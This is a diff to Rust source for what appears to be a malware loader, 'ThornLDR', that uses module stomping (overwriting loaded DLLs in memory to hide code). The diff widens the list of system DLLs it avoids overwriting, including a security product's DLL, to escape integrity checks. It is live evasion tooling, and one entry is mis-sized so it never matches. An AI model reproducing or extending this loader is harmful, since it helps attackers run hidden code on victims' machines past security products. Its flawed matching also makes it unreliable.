@@ -97,13 +97,35 @@ unsafe fn utf16_eq_ascii(buf: *const u16, ascii: &[u8]) -> bool {
     true
 }
 
-/// DLLs that must never be stomped — either called by ThornLDR itself or
-/// security products with self-integrity checks.
+/// DLLs that must never be stomped — actively called by the host process,
+/// called by ThornLDR itself, or security products with self-integrity checks.
+/// Overwriting any of these after they are in active use will crash the process.
 unsafe fn is_denied(buf: *const u16, chars: usize) -> bool {
     match chars {
-        9  => utf16_eq_ascii(buf, b"ntdll.dll"),
-        11 => utf16_eq_ascii(buf, b"hmpalert.dll"),
-        12 => utf16_eq_ascii(buf, b"kernel32.dll"),
+        // 9 chars
+        9  => utf16_eq_ascii(buf, b"ntdll.dll")
+            || utf16_eq_ascii(buf, b"gdi32.dll")
+            || utf16_eq_ascii(buf, b"imm32.dll")
+            || utf16_eq_ascii(buf, b"ole32.dll"),
+        // 10 chars
+        10 => utf16_eq_ascii(buf, b"user32.dll")
+            || utf16_eq_ascii(buf, b"win32u.dll")
+            || utf16_eq_ascii(buf, b"msvcrt.dll")
+            || utf16_eq_ascii(buf, b"rpcrt4.dll"),
+        // 11 chars
+        11 => utf16_eq_ascii(buf, b"combase.dll")
+            || utf16_eq_ascii(buf, b"sechost.dll")
+            || utf16_eq_ascii(buf, b"shlwapi.dll")
+            || utf16_eq_ascii(buf, b"hmpalert.dll"),
+        // 12 chars
+        12 => utf16_eq_ascii(buf, b"kernel32.dll")
+            || utf16_eq_ascii(buf, b"advapi32.dll")
+            || utf16_eq_ascii(buf, b"ucrtbase.dll")
+            || utf16_eq_ascii(buf, b"oleaut32.dll"),
+        // 13 chars
+        13 => utf16_eq_ascii(buf, b"gdi32full.dll")
+            || utf16_eq_ascii(buf, b"cryptbase.dll"),
+        // 14 chars
         14 => utf16_eq_ascii(buf, b"kernelbase.dll"),
         _  => false,
     }
